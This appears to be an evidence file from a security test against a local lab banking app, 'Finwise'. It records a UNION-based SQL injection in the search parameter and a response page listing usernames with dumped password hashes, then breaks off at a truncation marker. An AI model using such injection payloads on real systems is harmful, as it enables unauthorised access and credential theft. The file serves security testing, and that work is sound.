@@ -1,0 +1,39 @@
+======================================================================
+pair-04_union_sqli_dump_hashes
+======================================================================
+
+--- REQUEST ---
+GET /search?q=x%25'%20UNION%20SELECT%20username,id,password%20FROM%20users--%20- HTTP/1.1
+Host: 127.0.0.1:5000
+Connection: close
+Cookie: session_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjMsInVzZXJuYW1lIjoiYm9iIiwicm9sZSI6InVzZXIiLCJpYXQiOjE3OTU5NTQwODl9.gGkt_TW8SDQfAq6NU0MYSLTBId2JGsVhpSuIeUwyCa0
+
+
+
+--- RESPONSE ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sun, 29 Nov 2026 12:08:09 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 1841
+Connection: close
+
+<!doctype html>
+<html><head><meta charset="utf-8"><title>Search Â· Finwise</title>
+<style>
+ body{font-family:system-ui,Arial,sans-serif;max-width:860px;margin:0 auto;padding:1rem;color:#1a1f29}
+ .nav{background:#0b2e4e;color:#fff;padding:.6rem 1rem;border-radius:8px;margin-bottom:1rem}
+ .nav a{color:#cfe3ff;margin-left:.8rem;text-decoration:none}
+ .card{border:1px solid #dde3ec;border-radius:10px;padding:1rem 1.25rem;margin:.8rem 0}
+ input,textarea{width:100%;padding:.5rem;margin:.3rem 0 .8rem;border:1px solid #ccd3df;border-radius:6px}
+ button{background:#0b6b3a;color:#fff;border:0;padding:.55rem 1rem;border-radius:6px;cursor:pointer}
+ table{border-collapse:collapse;width:100%} td,th{border-bottom:1px solid #eee;padding:.4rem;text-align:left}
+ .bal{font-size:1.8rem;font-weight:700}
+ .muted{color:#5a6577;font-size:.9rem}
+</style></head>
+<body><div class="nav"><b>Finwise</b> <a href="/dashboard">Dashboard</a> <a href="/activity">Activity</a> <a href="/transfer">Transfer</a> <a href="/search">Search</a> <a href="/support">Support</a> <a href="/profile">Profile</a>  <a href="/logout">Logout (bob)</a></div><div class="card"><h2>Search your transactions</h2>
+      <form method="get"><input name="q" value="x%' UNION SELECT username,id,password FROM users-- -" placeholder="search notes...">
+      <button>Search</button></form>
+      <p class="muted">Showing results for: x%' UNION SELECT username,id,password FROM users-- -</p>
+      <table><tr><th>Counterparty</th><th>Amount</th><th>Note</th></tr><tr><td>admin</td><td>1</td><td>0192023a7bbd73250516f069df18b500</td></tr><tr><td>alic
+...[truncated for evidence]...
